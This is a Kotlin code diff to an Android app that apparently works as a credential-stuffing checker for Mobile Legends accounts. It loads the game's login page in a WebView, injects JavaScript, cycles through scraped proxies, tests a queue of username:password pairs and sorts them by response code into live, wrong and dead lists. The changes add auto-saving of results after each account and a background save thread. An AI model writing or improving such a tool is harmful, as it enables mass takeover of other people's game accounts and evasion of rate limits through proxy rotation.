@@ -9,6 +9,7 @@ import androidx.activity.result.contract.ActivityResultContracts
 import org.json.JSONObject
 import java.io.File
 import java.io.InputStreamReader
+import java.util.concurrent.Executors
 
 class MainActivity : ComponentActivity() {
     private lateinit var webView: WebView
@@ -26,11 +27,13 @@ class MainActivity : ComponentActivity() {
     private var currentEntry = ""
     private var processed = false
     private var totalAccounts = 0
-    private var startIndex = 0  // Untuk resume
     
     private val proxies = mutableListOf<String>()
     private var proxyIndex = 0
     private val proxyLock = Any()
+    
+    // Background thread untuk file I/O (biar nggak nge-lag UI)
+    private val ioExecutor = Executors.newSingleThreadExecutor()
     
     private val proxySources = listOf(
         "https://api.proxyscrape.com/v2/?request=displayproxies&protocol=http&timeout=10000&country=id,sg,my,th,vn,ph,jp,kr&ssl=all&anonymity=all",
@@ -60,11 +63,6 @@ class MainActivity : ComponentActivity() {
                 if (url?.contains("login-new") == true && !uiReady) {
                     uiReady = true
                     v?.postDelayed({ v.evaluateJavascript("showPicker()", null) }, 1500)
-                }
-                // FIX #1: Setelah reload karena 1086, lanjut next()
-                if (url?.contains("login-new") == true && uiReady && busy && paused == false && currentEntry.isNotEmpty()) {
-                    // Halaman baru saja di-reload, form login sudah siap, lanjut cek akun berikutnya
-                    // Tapi currentEntry masih isi akun yang udah diproses, jadi skip
                 }
             }
         }
@@ -122,11 +120,10 @@ class MainActivity : ComponentActivity() {
         }
     }
     
-    // ===== FIX #3: PAUSE/RESUME =====
     fun togglePause() {
         paused = !paused
         if (paused) {
-            saveProgress()
+            saveProgressNow()
             webView.evaluateJavascript("log('[PAUSED] Checking dihentikan. Klik RESUME untuk lanjut.');", null)
         } else {
             webView.evaluateJavascript("log('[RESUMED] Lanjut checking...');", null)
@@ -134,26 +131,36 @@ class MainActivity : ComponentActivity() {
         }
     }
     
-    private fun saveProgress() {
-        try {
-            val dir = getExternalFilesDir(null) ?: return
-            // Simpan hasil
-            mapOf("live.txt" to live, "live_need_email.txt" to liveNeedEmail, "wrong.txt" to wrong, "die.txt" to die, "other.txt" to other)
-                .forEach { (n, l) -> if (l.isNotEmpty()) File(dir, n).writeText(l.joinToString("\n")) }
-            // Simpan queue yang belum dicek + proxy state
-            val progress = JSONObject()
-            progress.put("startIndex", startIndex)
-            progress.put("totalAccounts", totalAccounts)
-            progress.put("queueSize", queue.size)
-            progress.put("proxyIndex", proxyIndex)
-            progress.put("live", live.size); progress.put("liveNeedEmail", liveNeedEmail.size)
-            progress.put("wrong", wrong.size); progress.put("die", die.size); progress.put("other", other.size)
-            // Simpan sisa queue
-            val queueArr = org.json.JSONArray()
-            queue.forEach { queueArr.put("${it.first}:${it.second}") }
-            progress.put("remainingQueue", queueArr)
-            File(dir, "progress.json").writeText(progress.toString(2))
-        } catch (e: Exception) {}
+    // ===== FIX: Auto-save setiap 1 akun =====
+    private fun saveProgressNow() {
+        ioExecutor.execute {
+            try {
+                val dir = getExternalFilesDir(null) ?: return@execute
+                // Simpan hasil ke file terpisah
+                mapOf(
+                    "live.txt" to live,
+                    "live_need_email.txt" to liveNeedEmail,
+                    "wrong.txt" to wrong,
+                    "die.txt" to die,
+                    "other.txt" to other
+                ).forEach { (n, l) ->
+                    if (l.isNotEmpty()) File(dir, n).writeText(l.joinToString("\n"))
+                }
+                // Simpan progress untuk resume
+                val progress = JSONObject()
+                progress.put("totalAccounts", totalAccounts)
+                progress.put("proxyIndex", proxyIndex)
+                progress.put("live", live.size)
+                progress.put("liveNeedEmail", liveNeedEmail.size)
+                progress.put("wrong", wrong.size)
+                progress.put("die", die.size)
+                progress.put("other", other.size)
+                val queueArr = org.json.JSONArray()
+                queue.forEach { queueArr.put("${it.first}:${it.second}") }
+                progress.put("remainingQueue", queueArr)
+                File(dir, "progress.json").writeText(progress.toString(2))
+            } catch (e: Exception) {}
+        }
     }
     
     private fun loadProgress(): Boolean {
@@ -162,10 +169,8 @@ class MainActivity : ComponentActivity() {
             val f = File(dir, "progress.json")
             if (!f.exists()) return false
             val progress = JSONObject(f.readText())
-            startIndex = progress.optInt("startIndex", 0)
             totalAccounts = progress.optInt("totalAccounts", 0)
             proxyIndex = progress.optInt("proxyIndex", 0)
-            // Restore queue
             val remainingArr = progress.optJSONArray("remainingQueue")
             if (remainingArr != null) {
                 for (i in 0 until remainingArr.length()) {
@@ -190,7 +195,6 @@ class MainActivity : ComponentActivity() {
         }
     }
     
-    // ===== CHECKING LOOP =====
     private fun next() {
         if (paused) return
         val item = queue.removeFirstOrNull() ?: return selesai()
@@ -212,24 +216,22 @@ class MainActivity : ComponentActivity() {
             code == 0 -> {
                 live.add(currentEntry)
                 webView.evaluateJavascript("log('[LIVE] $currentEntry')", null)
-                currentEntry = ""
-                busy = false
-                next()
             }
             code == 1086 -> {
                 liveNeedEmail.add(currentEntry)
                 webView.evaluateJavascript("log('[LIVE_NEED_EMAIL] $currentEntry')", null)
                 currentEntry = ""
                 busy = false
-                // FIX #1: Reload halaman login sebelum lanjut, biar form login muncul lagi
+                // Auto-save dulu sebelum reload
+                saveProgressNow()
+                // Reload halaman login
                 webView.evaluateJavascript("log('[RELOAD] Halaman login di-reload...');", null)
-                uiReady = false  // Reset flag biar onPageFinished trigger showPicker (tapi kita skip showPicker)
+                uiReady = false
                 webView.webViewClient = object : WebViewClient() {
                     override fun onPageFinished(v: WebView?, url: String?) {
                         v?.evaluateJavascript(JS_INJECT, null)
                         if (url?.contains("login-new") == true) {
                             uiReady = true
-                            // Jangan showPicker, langsung next()
                             if (queue.isNotEmpty() && !paused) {
                                 v?.postDelayed({ next() }, 1500)
                             }
@@ -237,16 +239,31 @@ class MainActivity : ComponentActivity() {
                     }
                 }
                 webView.loadUrl("https://mtacc.mobilelegends.com/v3.0/inapp/login-new")
+                return
             }
-            code == 1002 -> { wrong.add(currentEntry); currentEntry = ""; busy = false; next() }
-            code == 1001 -> { die.add(currentEntry); currentEntry = ""; busy = false; next() }
-            else -> { other.add(currentEntry); currentEntry = ""; busy = false; next() }
+            code == 1002 -> {
+                wrong.add(currentEntry)
+                webView.evaluateJavascript("log('[WRONG] $currentEntry')", null)
+            }
+            code == 1001 -> {
+                die.add(currentEntry)
+                webView.evaluateJavascript("log('[DIE] $currentEntry')", null)
+            }
+            else -> {
+                other.add(currentEntry)
+                webView.evaluateJavascript("log('[OTHER] $currentEntry (code=$code)')", null)
+            }
         }
+        currentEntry = ""
+        busy = false
+        // ===== Auto-save setiap 1 akun selesai =====
+        saveProgressNow()
+        next()
     }
     
     private fun selesai() {
         proxyFetcher?.cancel(true)
-        saveProgress()
+        saveProgressNow()
         webView.evaluateJavascript(
             "hidePicker();log('=== SELESAI ===');log('LIVE: ${live.size}');log('LIVE_NEED_EMAIL: ${liveNeedEmail.size}');log('WRONG: ${wrong.size}');log('DIE: ${die.size}');log('OTHER: ${other.size}');", 
             null
